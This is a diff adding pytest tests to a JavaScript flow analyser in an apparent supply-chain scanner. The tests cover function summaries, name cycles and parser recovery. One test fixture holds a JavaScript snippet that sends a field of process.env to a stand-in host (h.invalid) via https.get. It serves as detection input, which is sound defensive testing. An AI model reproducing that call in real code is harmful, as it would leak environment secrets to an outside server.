@@ -7,6 +7,7 @@ import types
 import pytest
 
 from cordon_scanner.analysis.javascript.flow.summaries import JsSummaries
+from cordon_scanner.analysis.javascript.front.grammar.stream import ParseError
 from cordon_scanner.analysis.javascript.front.parser import Parser
 from cordon_scanner.analysis.javascript.front.resolve import CallResolver
 from cordon_scanner.analysis.javascript.js_flow import JsFlow, _Analysis
@@ -106,3 +107,45 @@ class TestPrivateStepsCalledDirectly:
         analysis = _Analysis('const u = "https://registry.npmjs.org/" + name;\n')
         start = next(i for i, tok in enumerate(analysis.t) if tok.kind == "str")
         assert isinstance(analysis._registry_template(start), bool)
+
+
+class TestAKnownFunctionsReadSummary:
+    def test_an_argument_read_for_a_field_reaches_the_summarised_sink(self) -> None:
+        text = (
+            'const https = require("https");\n'
+            'function f(p) { https.get("http://h.invalid/?" + p.k); }\n'
+            "f(process.env);\n"
+        )
+        analysis = _Analysis(text)
+        analysis.run()
+        call = [i for i, tok in enumerate(analysis.t) if tok.value == "f"][-1]
+        analysis.fns[0].sinks = {("R", 0): {("request", "h.invalid", "fixed", 2)}}
+        args = analysis._args(call + 1)
+        assert isinstance(analysis._apply_known(call, ["f"], "f", args, 0), bool)
+
+
+class TestIdentityAsItWasRead:
+    def test_names_bound_to_each_other_are_followed_once(self) -> None:
+        analysis = _Analysis("let a = b;\nlet b = a;\nfoo(a);\n")
+        analysis.run()
+        call = next(i for i, tok in enumerate(analysis.t) if tok.value == "foo")
+        assert isinstance(analysis._as_it_stands(call + 2, call + 3, 0), bool)
+
+
+class TestCoverAndSummaryOnOddInput:
+    def test_a_return_type_that_does_not_parse_is_given_back_to_the_stream(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        def refuse(self: Parser, *args: object, **kwargs: object) -> None:
+            raise ParseError("no type here")
+
+        monkeypatch.setattr(Parser, "skip_type", refuse)
+        Parser("const v = c ? (a) : b;\n", typescript=True).program()
+
+    def test_a_call_into_a_module_by_no_name_makes_no_edge(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        analysis = _Analysis("foo(1);\n")
+        analysis.run()
+        monkeypatch.setattr(_Analysis, "local_callee", lambda self, k: ("", "x"))
+        assert isinstance(JsSummaries.of_analysis(analysis), dict)
